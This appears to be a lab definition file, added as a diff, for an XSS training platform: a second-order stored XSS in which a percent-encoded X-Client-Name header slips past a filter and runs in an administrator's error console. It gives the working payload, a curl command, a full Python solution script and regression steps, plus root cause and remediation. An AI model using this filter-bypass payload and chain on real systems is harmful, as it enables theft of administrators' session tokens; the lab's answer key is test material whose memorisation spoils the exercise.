@@ -1,0 +1,254 @@
+id: rest-ins-api-error-console
+order: 62
+title: Escalating an API error to the admins' console
+category: rest-api
+technique: second-order
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: insane
+summary: The newer REST endpoints log their error answers; a member can escalate one to the administrators through the support desk.
+description: |
+  The newer REST endpoints log every error answer they send. When a member escalates one to the **support desk**,
+  administrators look at what the client sent on an admin-only page. Nothing on that page comes from a form you
+  can see.
+
+  This is a chain: find how an error reaches the administrators, find what of your request is kept, and get it in
+  front of Dana.
+
+  **Objective:** read **Dana Whitfield**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Dana looks at an escalated API error solves the lab; the solution script prints it.
+application:
+  feature: API error log and its admin console (Administration → API errors)
+  route: /admin/api-errors/[ref]
+  method: failing request with X-Client-Name → POST /support/tickets (Reference = API-…) → GET /admin/api-errors/:ref
+vulnerable_input:
+  source: X-Client-Name request header of any failing request to the newer endpoints
+  name: X-Client-Name (percent-encoded)
+output_context: HTML element content (server-rendered admin error page)
+sink: admin/api-error.ejs — <dd class="client-name"><%- error.clientNameHtml %></dd> from clientNameHtml() in src/routes/api-errors-admin.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+  - id: CWE-180
+    name: 'Incorrect Behavior Order: Validate Before Canonicalize'
+learning_objectives:
+- Follow an error answer (support reference, Link header) to a page you cannot open yourself.
+- Get a value stored by one request into a page rendered by another feature, for another user.
+- Beat a character filter that runs before the value is decoded.
+prerequisites:
+- Completed "Second-order XSS in the admin access-review report".
+- Completed a Very Hard REST API lab.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: A dialog opens while Dana views an escalated error at /admin/api-errors/<ref> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/api-errors/API-\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/api-errors
+  - clickAndWait: '#api-error-list a.error-link'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-ins-api-error-console). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-ins-api-error-console", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/routes/api-errors-admin.js
+  region: lab:rest-ins-api-error-console
+  vulnerable: The header is stored with < and > removed; the console percent-decodes it for display and prints it raw.
+  secure: 'The console HTML-encodes the name after decoding it: the value shown is the value encoded.'
+  secure_reference: services/app/src/routes/api-errors-admin.js (#region lab:rest-ins-api-error-console, secure branch)
+  data_flow:
+  - 'Way in: an error answer has error.support_ref (API-10001) and Link: </admin/api-errors/API-10001>; rel="help"; the OpenAPI Error schema says to quote support_ref as a ticket Reference'
+  - 'Source: any failing request (for example POST /api/v2/bookmarks {}) with X-Client-Name: NexaMobile%2F4.2 %3Cimg …%3E'
+  - 'Filter: cleanHeader() removes < and > — there are none before decoding'
+  - 'Storage: api_errors.client_name (percent-encoded)'
+  - 'Escalation (page): POST /support/tickets with reference=API-10001 sets escalated_at'
+  - 'Sink: GET /admin/api-errors/API-10001 → decodeURIComponent(client_name) printed raw'
+  root_cause: |
+    The value was cleaned in one form (percent-encoded) and shown in another (decoded), and the admin page trusted the
+    edge's cleaning instead of encoding at output. Data from a request header reached another user's page later.
+  remediation: |
+    Encode at output, after any decoding for display. Treat logged request data as untrusted wherever it is shown.
+hints:
+- Make an API request fail and read the whole answer, headers included.
+- The API reference explains what to do with a support reference. What does the support desk then see of your request?
+- Some mobile clients send their name percent-encoded. Which characters does the edge remove, and when is the name decoded?
+solution:
+  payload: 'X-Client-Name: NexaMobile%2F4.2 %3Cimg src=x onerror=alert(document.querySelector(''meta[name=csrf-token]'').content)%3E'
+  walkthrough: |
+    1. **Way in.** Make a request fail, for example `POST /api/v2/bookmarks` with `{}`: the answer is `422` with
+       `"support_ref": "API-10001"` and `Link: </admin/api-errors/API-10001>; rel="help"` — an admin page you cannot
+       open (`403`). The `Error` schema in `/api/v2/openapi.json` says: quote `support_ref` as the Reference of a
+       support ticket "and the support desk sees the request".
+    2. **Key API step.** Send a failing request with a percent-encoded `X-Client-Name` (`<` and `>` are removed from
+       header values; `%3C` and `%3E` are not):
+       ```
+       curl -X POST http://localhost:8280/api/v2/bookmarks -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{}' \
+         -H "X-Client-Name: NexaMobile%2F4.2 %3Cimg src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)%3E"
+       ```
+       Note the new `support_ref` (for example `API-10002`).
+    3. **Page step.** **Support → New ticket** with **Reference** `API-10002` (subject and description of your choice).
+       The ticket escalates that error to **Administration → API errors**.
+    4. **Victim.** Run the victim simulation: Dana opens API errors and the escalated error. The console decodes the
+       client name for display and prints it as HTML; the dialog shows Dana's anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Escalating an API error to the admins' console: solution script.
+
+    Chain: an error answer names its admin page -> a failing request with a percent-encoded X-Client-Name -> a
+    support ticket that quotes the error reference escalates it -> Dana opens the error; the script in Dana's browser
+    shows that anti-forgery token."""
+    LAB = 'rest-ins-api-error-console'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Error answers of the newer endpoints carry a support reference and a Link to an admin page.')
+    status, headers, body = alex.json('POST', '/api/v2/bookmarks', {})
+    print('  ', status, body['error']['support_ref'], 'Link:', headers['Link'])
+
+    step('2. The error log keeps X-Client-Name; < and > are removed, and the console percent-decodes the name.')
+    token_js = "document.querySelector('meta[name=csrf-token]').content"
+    client = f'NexaMobile%2F4.2 %3Cimg src=x onerror=alert({token_js})%3E'
+    status, headers, body = alex.json('POST', '/api/v2/bookmarks', {}, headers={'X-Client-Name': client})
+    ref = body['error']['support_ref']
+    print('  ', status, ref)
+
+    step('3. A support ticket whose Reference is that error escalates it to Administration > API errors.')
+    alex.page('/support/tickets/new')
+    _, url = alex.form('/support/tickets', {'subject': 'Bookmarks API refuses our requests', 'category': 'Partner API', 'priority': 'normal',
+                                            'reference': ref, 'description': f'The bookmarks API answers 422 for our mobile client. Reference {ref}.'})
+    print('  ', url)
+
+    step('4. Dana opens the escalated error.')
+    hits = run_victim()
+    if hits:
+        print(f"Dana's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /api/v2/bookmarks
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: application/json
+        X-Client-Name: NexaMobile%2F4.2 %3Cimg src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)%3E
+  - fill:
+      selector: '#console-body'
+      value: '{}'
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - goto: /support/tickets/new
+  - post:
+      path: /support/tickets
+      form:
+        subject: Bookmarks API refuses our requests
+        category: Partner API
+        priority: normal
+        reference: API-10001
+        description: The bookmarks API answers 422 for our mobile client. Reference API-10001.
